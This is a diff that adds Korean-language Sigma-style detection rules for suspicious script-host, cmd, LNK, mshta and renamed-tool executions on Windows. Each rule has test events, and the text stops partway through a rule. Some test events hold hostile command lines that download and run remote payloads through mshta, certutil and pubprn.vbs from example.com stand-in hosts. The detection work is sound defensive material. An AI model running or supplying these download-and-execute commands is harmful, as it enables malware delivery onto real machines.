@@ -1,0 +1,627 @@
+# 스크립트 실행기의 의심 경로·확장자, 의심 위치에서의 실행, 이름을 바꾼 시스템 도구 실행
+area: windows-lolbin-exec
+defaults:
+  logsource: {product: windows, category: process_creation}
+  tags: [attack.execution]
+lists:
+  wsh: &wsh ['\wscript.exe', '\cscript.exe']
+rules:
+  # ------------------------------------------------------------------ wscript / cscript
+  - key: lbe-wsh-script-in-downloads
+    title: 다운로드 폴더의 VBS/JS 스크립트 실행
+    description: wscript·cscript 가 Downloads 폴더의 스크립트를 실행했다. 웹이나 메일에서 받은 악성 스크립트를 사용자가 직접 연 경우가 대부분이다.
+    level: medium
+    tags: [attack.t1059.005, attack.t1059.007, attack.t1204.002]
+    detection:
+      sel_img:
+        - Image|endswith: *wsh
+        - OriginalFileName: ['wscript.exe', 'cscript.exe']
+      sel_path:
+        CommandLine|contains: '\Downloads\'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: '"C:\Windows\System32\WScript.exe" "C:\Users\kim\Downloads\계약서_확인.js"'}}
+        - win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\cscript.exe', CommandLine: 'cscript //nologo C:\Users\kim\Downloads\a.vbs'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cscript.exe', CommandLine: 'cscript //nologo C:\Windows\System32\slmgr.vbs /dli'}}
+
+  - key: lbe-wsh-script-in-public-perflogs
+    title: 공용·로그 폴더의 VBS/JS 스크립트 실행
+    description: wscript·cscript 가 C:\Users\Public·PerfLogs·휴지통 같은 곳의 스크립트를 실행했다. 악성코드가 아무나 쓸 수 있는 폴더에 스크립트를 떨어뜨려 실행하는 모습이다.
+    level: high
+    tags: [attack.t1059.005, attack.t1059.007]
+    detection:
+      sel_img:
+        - Image|endswith: *wsh
+        - OriginalFileName: ['wscript.exe', 'cscript.exe']
+      sel_path:
+        CommandLine|contains: ['\Users\Public\', '%PUBLIC%', '\PerfLogs\', '\$Recycle.Bin\', '\Windows\Tasks\', '\Windows\Fonts\', '\Windows\debug\']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript.exe //B C:\Users\Public\Libraries\run.vbs'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript.exe "C:\Program Files\Vendor\scripts\start.vbs"'}}
+
+  - key: lbe-wsh-script-in-programdata-appdata-root
+    title: ProgramData·AppData 최상위 폴더의 스크립트 실행
+    description: wscript·cscript 가 C:\ProgramData 나 AppData\Roaming 바로 아래에 있는 스크립트를 실행했다. 정상 프로그램은 보통 자기 이름의 하위 폴더를 쓰며, 악성코드는 최상위에 파일을 두는 경우가 많다.
+    level: medium
+    tags: [attack.t1059.005, attack.t1059.007]
+    detection:
+      sel_img:
+        - Image|endswith: *wsh
+        - OriginalFileName: ['wscript.exe', 'cscript.exe']
+      sel_path:
+        CommandLine|re: '(?i)(\\ProgramData|\\AppData\\Roaming|\\AppData\\Local)\\[^\\"]+\.(js|jse|vbs|vbe|wsf|wsh)\b'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript.exe "C:\ProgramData\update.vbs"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript.exe "C:\ProgramData\Vendor\Agent\health.vbs"'}}
+
+  - key: lbe-wsh-script-from-archive-temp
+    title: 압축 파일 안에서 바로 연 스크립트 실행
+    description: 압축 프로그램이나 Windows 압축 폴더가 임시로 풀어 놓은 위치(Temp1_·Rar$·7z)의 스크립트가 실행됐다. 메일로 받은 ZIP 속 악성 스크립트를 더블클릭한 전형적인 모습이다.
+    level: high
+    tags: [attack.t1204.002, attack.t1059.007]
+    detection:
+      sel_img:
+        - Image|endswith: *wsh
+        - OriginalFileName: ['wscript.exe', 'cscript.exe']
+      sel_path:
+        CommandLine|contains: ['\Temp\Temp1_', '\Temp\Rar$', '\Temp\7z', '\Temp\Bandizip\', '\Temp\ALZ', '.zip\']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: '"C:\Windows\System32\WScript.exe" "C:\Users\kim\AppData\Local\Temp\Temp1_세금계산서.zip\세금계산서.js"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: '"C:\Windows\System32\WScript.exe" "C:\Users\kim\Documents\scripts\backup.vbs"'}}
+
+  - key: lbe-wsh-script-from-inetcache
+    title: 메일·브라우저 임시 캐시 폴더의 스크립트 실행
+    description: Outlook 첨부 임시 폴더(Content.Outlook)나 인터넷 캐시(INetCache)의 스크립트가 실행됐다. 메일 첨부 스크립트를 저장하지 않고 바로 연 경우다.
+    level: high
+    tags: [attack.t1204.002, attack.t1566.001]
+    detection:
+      sel_img:
+        - Image|endswith: *wsh
+        - OriginalFileName: ['wscript.exe', 'cscript.exe']
+      sel_path:
+        CommandLine|contains: ['\Content.Outlook\', '\INetCache\', '\Temporary Internet Files\', '\Content.IE5\']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript.exe "C:\Users\kim\AppData\Local\Microsoft\Windows\INetCache\Content.Outlook\ZX81\order.vbs"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript.exe "C:\Users\kim\Documents\order.vbs"'}}
+
+  - key: lbe-wsh-encoded-script
+    title: 인코딩된 스크립트(.jse/.vbe) 실행
+    description: 내용을 알아보기 어렵게 인코딩한 .jse·.vbe 스크립트나 Encode 엔진을 실행했다. 정상 업무에서는 드물고 악성 스크립트가 분석을 피하려 자주 쓴다.
+    level: high
+    tags: [attack.t1059.005, attack.t1027]
+    detection:
+      sel_img:
+        - Image|endswith: *wsh
+        - OriginalFileName: ['wscript.exe', 'cscript.exe']
+      sel_enc:
+        - CommandLine|re: '(?i)\.(jse|vbe)\b'
+        - CommandLine|contains: ['VBScript.Encode', 'JScript.Encode']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript.exe C:\Users\kim\AppData\Local\Temp\a.jse'}}
+        - win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\cscript.exe', CommandLine: 'cscript //E:VBScript.Encode C:\ProgramData\x.txt'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript.exe C:\Scripts\inventory.vbs'}}
+
+  - key: lbe-wsh-engine-on-non-script-file
+    title: 스크립트 엔진을 지정해 일반 파일을 스크립트로 실행 (//E:)
+    description: wscript·cscript 에 //E:jscript 나 //E:vbscript 로 엔진을 지정해 .txt·.log·.jpg 같은 파일을 실행한다. 스크립트를 평범한 파일로 위장하는 수법이다.
+    level: high
+    tags: [attack.t1059.005, attack.t1036]
+    detection:
+      sel_img:
+        - Image|endswith: *wsh
+        - OriginalFileName: ['wscript.exe', 'cscript.exe']
+      sel_engine:
+        CommandLine|contains: ['/e:jscript', '/e:vbscript', '/e:javascript', '/e:{']
+      sel_ext:
+        CommandLine|re: '(?i)\.(txt|log|dat|tmp|jpe?g|png|gif|ini|csv|bin|doc|pdf)\b'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cscript.exe', CommandLine: 'cscript.exe //E:jscript C:\Users\Public\readme.txt'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cscript.exe', CommandLine: 'cscript.exe //E:jscript C:\Scripts\build.js'}}
+
+  - key: lbe-wsh-double-extension
+    title: 문서처럼 위장한 이중 확장자 스크립트 실행 (.pdf.js 등)
+    description: 파일 이름이 .pdf.js·.docx.vbs·.jpg.wsf 처럼 문서 확장자 뒤에 스크립트 확장자가 붙어 있다. 확장자 숨김 설정을 노려 문서인 척 실행을 유도하는 수법이다.
+    level: high
+    tags: [attack.t1036.007, attack.t1204.002]
+    detection:
+      sel_img:
+        - Image|endswith: *wsh
+        - OriginalFileName: ['wscript.exe', 'cscript.exe']
+      sel_ext:
+        CommandLine|re: '(?i)\.(pdf|docx?|xlsx?|pptx?|hwpx?|jpe?g|png|txt|zip)\s*\.(js|jse|vbs|vbe|wsf|wsh)\b'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript.exe "C:\Users\kim\Downloads\급여명세서.pdf.js"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript.exe "C:\Scripts\export-pdf.js"'}}
+
+  - key: lbe-wsh-webdav-script
+    title: WebDAV(인터넷 공유) 경로의 스크립트 실행
+    description: wscript·cscript 가 \\서버@SSL\ 이나 DavWWWRoot 같은 인터넷 WebDAV 경로의 스크립트를 실행한다. 피싱 바로가기가 외부 서버의 스크립트를 바로 실행하는 수법이다.
+    level: high
+    tags: [attack.t1059.005, attack.t1204.002]
+    detection:
+      sel_img:
+        - Image|endswith: *wsh
+        - OriginalFileName: ['wscript.exe', 'cscript.exe']
+      sel_dav:
+        CommandLine|contains: ['@SSL\', 'DavWWWRoot', '@80\', '@443\', '@8080\']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript.exe \\files.example.com@SSL\DavWWWRoot\a.js'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript.exe \\corp.example.com\NETLOGON\logon.vbs'}}
+
+  - key: lbe-wsh-script-on-other-drive-root
+    title: 다른 드라이브(ISO·USB 등) 최상위의 스크립트 실행
+    description: 'wscript·cscript 가 D:·E: 같은 다른 드라이브 바로 아래의 스크립트를 실행했다. ISO·IMG 파일을 열면 생기는 가상 드라이브나 USB 를 이용한 악성 스크립트 유포에서 흔하다.'
+    level: medium
+    tags: [attack.t1204.002, attack.t1553.005, attack.t1091]
+    detection:
+      sel_img:
+        - Image|endswith: *wsh
+        - OriginalFileName: ['wscript.exe', 'cscript.exe']
+      sel_drive:
+        CommandLine|re: '(?i)\s"?[D-Z]:\\[^\\"]+\.(js|jse|vbs|vbe|wsf|wsh)\b'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', ParentImage: 'C:\Windows\explorer.exe', CommandLine: '"C:\Windows\System32\WScript.exe" "E:\Invoice.js"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: '"C:\Windows\System32\WScript.exe" "D:\Admin\Scripts\cleanup.vbs"'}}
+
+  - key: lbe-wsh-padded-filename
+    title: 공백으로 진짜 확장자를 숨긴 스크립트 실행
+    description: 파일 이름에 공백을 길게 넣어 뒤쪽의 .js·.vbs 확장자가 탐색기에서 잘려 보이게 한 스크립트가 실행됐다. 문서 파일인 척 속이는 수법이다.
+    level: high
+    tags: [attack.t1036, attack.t1204.002]
+    detection:
+      sel_img:
+        - Image|endswith: *wsh
+        - OriginalFileName: ['wscript.exe', 'cscript.exe']
+      sel_pad:
+        CommandLine|re: '(?i)\s{8,}\.(js|jse|vbs|vbe|wsf|hta)\b|\.(pdf|docx?|xlsx?|hwp)\s{8,}'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript.exe "C:\Users\kim\Downloads\견적서.pdf                    .js"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript.exe "C:\Users\kim\Downloads\견적서 정리.js"'}}
+
+  - key: lbe-wsh-startup-folder-script
+    title: 시작프로그램 폴더의 스크립트 실행
+    description: 시작프로그램(Startup) 폴더에 놓인 VBS/JS 스크립트가 실행됐다. 악성코드가 로그인할 때마다 다시 실행되도록 스크립트를 넣어 두는 흔한 방법이다.
+    level: medium
+    tags: [attack.persistence, attack.t1547.001]
+    detection:
+      sel_img:
+        - Image|endswith: *wsh
+        - OriginalFileName: ['wscript.exe', 'cscript.exe']
+      sel_path:
+        CommandLine|contains: '\Start Menu\Programs\Startup\'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', ParentImage: 'C:\Windows\explorer.exe', CommandLine: '"C:\Windows\System32\WScript.exe" "C:\Users\kim\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\sync.vbs"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', ParentImage: 'C:\Windows\explorer.exe', CommandLine: '"C:\Windows\System32\WScript.exe" "C:\Users\kim\Desktop\hello.vbs"'}}
+
+  - key: lbe-pubprn-script-moniker
+    title: pubprn.vbs 로 원격 스크립트 실행
+    description: '프린터 게시 스크립트 pubprn.vbs 의 인자에 script: 주소를 넣어 원격 스크립트를 실행한다. 서명된 Microsoft 스크립트를 악용하는 우회 수법이다.'
+    level: high
+    tags: [attack.t1216.001]
+    detection:
+      sel_img:
+        - Image|endswith: *wsh
+        - OriginalFileName: ['wscript.exe', 'cscript.exe']
+      sel_cmd:
+        CommandLine|contains|all: ['pubprn', 'script:']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cscript.exe', CommandLine: 'cscript /b C:\Windows\System32\Printing_Admin_Scripts\en-US\pubprn.vbs 127.0.0.1 script:https://x.example.com/a.sct'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cscript.exe', CommandLine: 'cscript C:\Windows\System32\Printing_Admin_Scripts\ko-KR\pubprn.vbs printsrv01 "LDAP://CN=Printers,DC=corp,DC=example,DC=com"'}}
+
+  # ------------------------------------------------------------------ cmd / LNK
+  - key: lbe-cmd-batch-in-public
+    title: 공용·로그 폴더의 배치 파일 실행
+    description: cmd 가 C:\Users\Public·PerfLogs·휴지통의 .bat/.cmd 파일을 실행했다. 누구나 쓸 수 있는 폴더에 악성 배치 파일을 두고 실행하는 모습이다.
+    level: medium
+    tags: [attack.t1059.003]
+    detection:
+      sel_img:
+        - Image|endswith: '\cmd.exe'
+        - OriginalFileName: Cmd.Exe
+      sel_path:
+        CommandLine|contains: ['\Users\Public\', '%PUBLIC%', '\PerfLogs\', '\$Recycle.Bin\']
+      sel_ext:
+        CommandLine|re: '(?i)\.(bat|cmd)\b'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', CommandLine: 'C:\Windows\system32\cmd.exe /c ""C:\Users\Public\Documents\run.bat" "'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', CommandLine: 'C:\Windows\system32\cmd.exe /c ""C:\Program Files\Vendor\start.bat" "'}}
+
+  - key: lbe-lnk-cmd-with-url
+    title: 바로가기(LNK)로 실행된 명령창이 인터넷 주소 사용
+    description: 탐색기에서 실행된 cmd 의 명령줄에 웹 주소와 다운로드·실행 도구가 함께 들어 있다. 악성 바로가기 파일이 클릭되자 외부에서 악성코드를 받아 오는 모습이다.
+    level: high
+    tags: [attack.t1204.002, attack.t1105]
+    detection:
+      sel_img:
+        - Image|endswith: '\cmd.exe'
+        - OriginalFileName: Cmd.Exe
+      sel_parent:
+        ParentImage|endswith: '\explorer.exe'
+      sel_url:
+        CommandLine|contains: ['http://', 'https://', '\\\\']
+      sel_tool:
+        CommandLine|contains: ['mshta', 'curl', 'certutil', 'bitsadmin', 'powershell', 'msiexec', 'rundll32', 'regsvr32', 'wscript', 'cscript', 'start /min', 'start /b']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', ParentImage: 'C:\Windows\explorer.exe', CommandLine: '"C:\Windows\System32\cmd.exe" /c start /min mshta https://x.example.com/p.hta'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', ParentImage: 'C:\Windows\explorer.exe', CommandLine: '"C:\Windows\System32\cmd.exe"'}}
+
+  - key: lbe-lnk-cmd-padded-args
+    title: 공백으로 명령을 숨긴 바로가기(LNK) 실행
+    description: 탐색기에서 실행된 cmd 의 명령줄에 공백이 수십 개 이어져 있다. 바로가기 속성 창에서 진짜 명령이 보이지 않도록 숨기는 악성 LNK 의 특징이다.
+    level: high
+    tags: [attack.t1204.002, attack.t1027]
+    detection:
+      sel_img:
+        - Image|endswith: '\cmd.exe'
+        - OriginalFileName: Cmd.Exe
+      sel_parent:
+        ParentImage|endswith: '\explorer.exe'
+      sel_pad:
+        CommandLine|re: '\s{40,}\S'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', ParentImage: 'C:\Windows\explorer.exe', CommandLine: 'cmd.exe /c                                                                                 start C:\Users\Public\a.vbs'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', ParentImage: 'C:\Windows\explorer.exe', CommandLine: 'cmd.exe /k cd /d D:\work'}}
+
+  - key: lbe-lnk-script-host-from-explorer-temp
+    title: 바로가기·압축 해제 직후 mshta/스크립트가 사용자 폴더 파일 실행
+    description: 탐색기에서 바로 mshta 가 실행되어 Temp·Downloads·Public 의 파일이나 다른 드라이브(ISO 등)의 파일을 연다. 악성 LNK·ISO 피싱 첨부의 흔한 실행 흐름이다.
+    level: high
+    tags: [attack.t1204.002, attack.t1218.005]
+    detection:
+      sel_img:
+        - Image|endswith: '\mshta.exe'
+        - OriginalFileName: MSHTA.EXE
+      sel_parent:
+        ParentImage|endswith: '\explorer.exe'
+      sel_path:
+        - CommandLine|contains: ['\Downloads\', '\AppData\Local\Temp\', '\Users\Public\']
+        - CommandLine|re: '(?i)\s"?[D-Z]:\\[^\\"]+(\s|"|$)'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\mshta.exe', ParentImage: 'C:\Windows\explorer.exe', CommandLine: '"C:\Windows\System32\mshta.exe" "E:\readme.hta" {1E460BD7-F1C3-4B2E-88BF-4E770A288AF5}{1E460BD7-F1C3-4B2E-88BF-4E770A288AF5}'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\mshta.exe', ParentImage: 'C:\Windows\explorer.exe', CommandLine: '"C:\Windows\System32\mshta.exe" "C:\Program Files\Vendor\welcome.hta"'}}
+
+  # ------------------------------------------------------------------ 의심 위치에서의 실행
+  - key: lbe-exec-from-recycle-bin
+    title: 휴지통 폴더 안에서 프로그램 실행
+    description: 휴지통($Recycle.Bin) 안의 실행 파일이 실행됐다. 사용자는 휴지통 안의 파일을 직접 실행할 수 없으므로 악성코드가 숨어 있는 경우가 대부분이다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1564.001]
+    detection:
+      sel:
+        Image|contains: ['\$Recycle.Bin\', '\RECYCLER\']
+      condition: sel
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\$Recycle.Bin\S-1-5-21-1111-2222-3333-1001\svchost.exe', CommandLine: 'svchost.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\svchost.exe', CommandLine: 'C:\Windows\system32\svchost.exe -k netsvcs -p'}}
+
+  - key: lbe-exec-from-public-perflogs
+    title: 공용·로그 폴더에서 실행 파일 실행
+    description: C:\Users\Public 이나 C:\PerfLogs 같은 곳의 실행 파일이 실행됐다. 누구나 쓸 수 있는 폴더라 악성코드가 자주 파일을 떨어뜨리는 위치다.
+    level: high
+    tags: [attack.t1204.002]
+    detection:
+      sel:
+        Image|contains: ['\Users\Public\', 'C:\PerfLogs\']
+      filter_shortcuts:
+        Image|contains: '\Users\Public\Desktop\'
+      condition: sel and not filter_shortcuts
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Users\Public\Libraries\svc.exe', CommandLine: 'svc.exe -k'}}
+        - win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\PerfLogs\a.exe', CommandLine: 'a.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Program Files\Vendor\app.exe', CommandLine: 'app.exe --user public'}}
+
+  - key: lbe-exec-from-programdata-root
+    title: ProgramData 최상위 폴더에서 실행 파일 실행
+    description: C:\ProgramData 바로 아래에 놓인 실행 파일이 실행됐다. 정상 프로그램은 보통 회사·제품 이름의 하위 폴더를 쓰므로 최상위 실행 파일은 의심스럽다.
+    level: medium
+    tags: [attack.t1204.002]
+    detection:
+      sel:
+        Image|re: '(?i)^[A-Z]:\\ProgramData\\[^\\]+\.(exe|scr|com|pif)$'
+      condition: sel
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\ProgramData\winupdate.exe', CommandLine: 'C:\ProgramData\winupdate.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.2211.5-0\MsMpEng.exe', CommandLine: 'MsMpEng.exe'}}
+
+  - key: lbe-exec-from-appdata-root
+    title: AppData 최상위 폴더에서 실행 파일 실행
+    description: AppData\Roaming 이나 AppData\Local 바로 아래에 놓인 실행 파일이 실행됐다. 정상 프로그램은 하위 폴더에 설치되므로, 최상위 실행 파일은 악성코드일 가능성이 있다.
+    level: medium
+    tags: [attack.t1204.002]
+    detection:
+      sel:
+        Image|re: '(?i)\\AppData\\(Roaming|Local|LocalLow)\\[^\\]+\.(exe|scr|com|pif)$'
+      condition: sel
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Users\kim\AppData\Roaming\chrome_update.exe', CommandLine: 'chrome_update.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Users\kim\AppData\Local\Programs\Microsoft VS Code\Code.exe', CommandLine: 'Code.exe'}}
+
+  - key: lbe-exec-from-windows-odd-folders
+    title: Windows 내부의 특이한 폴더(Fonts·Help·debug 등)에서 실행 파일 실행
+    description: C:\Windows\Fonts·Help·debug·Tasks·IME 처럼 실행 파일이 있을 이유가 없는 Windows 폴더에서 프로그램이 실행됐다. 시스템 폴더에 숨어든 악성코드일 가능성이 높다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1036.005]
+    detection:
+      sel:
+        Image|contains: ['C:\Windows\Fonts\', 'C:\Windows\Help\', 'C:\Windows\debug\', 'C:\Windows\Tasks\', 'C:\Windows\Media\', 'C:\Windows\Cursors\', 'C:\Windows\addins\', 'C:\Windows\repair\', 'C:\Windows\System32\Tasks\']
+      condition: sel
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\Fonts\csrss.exe', CommandLine: 'csrss.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\fontdrvhost.exe', CommandLine: 'fontdrvhost.exe'}}
+
+  - key: lbe-exec-from-inetcache
+    title: 인터넷·메일 캐시 폴더에서 실행 파일 실행
+    description: 브라우저·메일의 임시 캐시(INetCache, Temporary Internet Files)에 있는 실행 파일이 실행됐다. 받은 첨부나 다운로드 파일을 저장하지 않고 바로 실행한 경우다.
+    level: high
+    tags: [attack.t1204.002]
+    detection:
+      sel:
+        Image|contains: ['\INetCache\', '\Temporary Internet Files\', '\Content.IE5\']
+      condition: sel
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Users\kim\AppData\Local\Microsoft\Windows\INetCache\IE\AB12\setup[1].exe', CommandLine: 'setup[1].exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Users\kim\Downloads\setup.exe', CommandLine: 'setup.exe'}}
+
+  - key: lbe-exec-double-extension
+    title: 문서처럼 위장한 이중 확장자 실행 파일 실행 (.pdf.exe 등)
+    description: 실행 파일 이름이 .pdf.exe·.docx.scr·.jpg.exe 처럼 문서 확장자 뒤에 실행 확장자가 붙어 있다. 확장자 숨김 설정을 노린 위장 수법이다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1036.007]
+    detection:
+      sel:
+        Image|re: '(?i)\.(pdf|docx?|xlsx?|pptx?|hwpx?|jpe?g|png|txt|zip|rar)\s*\.(exe|scr|com|pif|bat|cmd)$'
+      condition: sel
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Users\kim\Downloads\사업계획서.hwp.exe', CommandLine: '"C:\Users\kim\Downloads\사업계획서.hwp.exe"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Program Files\Adobe\Acrobat DC\Acrobat\Acrobat.exe', CommandLine: 'Acrobat.exe C:\docs\a.pdf'}}
+
+  - key: lbe-exec-screensaver-user-path
+    title: 사용자 폴더의 화면보호기(.scr) 파일 실행
+    description: Downloads·Desktop·Temp 등 사용자 폴더의 .scr 파일이 실행됐다. .scr 은 실행 파일과 같아서 문서·사진으로 위장한 악성코드에 자주 쓰인다.
+    level: high
+    tags: [attack.t1204.002, attack.t1036]
+    detection:
+      sel_ext:
+        Image|endswith: '.scr'
+      sel_path:
+        Image|contains: ['\Users\', '\Temp\', '\ProgramData\']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Users\kim\Downloads\사진_001.scr', CommandLine: '"C:\Users\kim\Downloads\사진_001.scr" /S'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\Bubbles.scr', CommandLine: 'Bubbles.scr /s'}}
+
+  - key: lbe-exec-rtlo-filename
+    title: 글자 방향 뒤집기 문자(RLO)로 위장한 파일 실행
+    description: 실행 파일 경로에 오른쪽-왼쪽 뒤집기 문자(U+202E)가 들어 있다. 'exe.pdf' 처럼 확장자를 거꾸로 보이게 해 문서로 착각하게 만드는 위장 수법이다.
+    level: critical
+    tags: [attack.defense_evasion, attack.t1036.002]
+    detection:
+      sel:
+        - Image|contains: "\u202E"
+        - CommandLine|contains: "\u202E"
+      condition: sel
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: "C:\\Users\\kim\\Downloads\\invoice\u202Efdp.exe", CommandLine: "invoice\u202Efdp.exe"}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Users\kim\Downloads\invoice.exe', CommandLine: 'invoice.exe'}}
+
+  # ------------------------------------------------------------------ 이름을 바꾼 시스템 도구 (OriginalFileName 불일치)
+  - key: lbe-renamed-certutil
+    title: 이름을 바꾼 certutil 실행
+    description: 파일 내부 정보로는 certutil 인데 다른 이름으로 실행됐다. 다운로드 도구 사용을 숨기려고 이름을 바꾼 것이다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1036.003]
+    detection:
+      sel:
+        OriginalFileName: CertUtil.exe
+      filter:
+        Image|endswith: '\certutil.exe'
+      condition: sel and not filter
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Users\Public\cu.exe', OriginalFileName: CertUtil.exe, CommandLine: 'cu.exe -urlcache -f http://x.example.com/a a'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\certutil.exe', OriginalFileName: CertUtil.exe, CommandLine: 'certutil -store my'}}
+
+  - key: lbe-renamed-rundll32-regsvr32
+    title: 이름을 바꾼 rundll32/regsvr32 실행
+    description: 파일 내부 정보로는 rundll32 나 regsvr32 인데 다른 이름으로 실행됐다. DLL 실행 도구를 이름만 바꿔 탐지를 피하려는 시도다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1036.003]
+    detection:
+      sel:
+        OriginalFileName: ['RUNDLL32.EXE', 'REGSVR32.EXE']
+      filter:
+        Image|endswith: ['\rundll32.exe', '\regsvr32.exe']
+      condition: sel and not filter
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\ProgramData\dllhost32.exe', OriginalFileName: RUNDLL32.EXE, CommandLine: 'dllhost32.exe C:\ProgramData\a.dll,Start'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\SysWOW64\rundll32.exe', OriginalFileName: RUNDLL32.EXE, CommandLine: 'rundll32.exe shell32.dll,Control_RunDLL'}}
+
+  - key: lbe-renamed-mshta
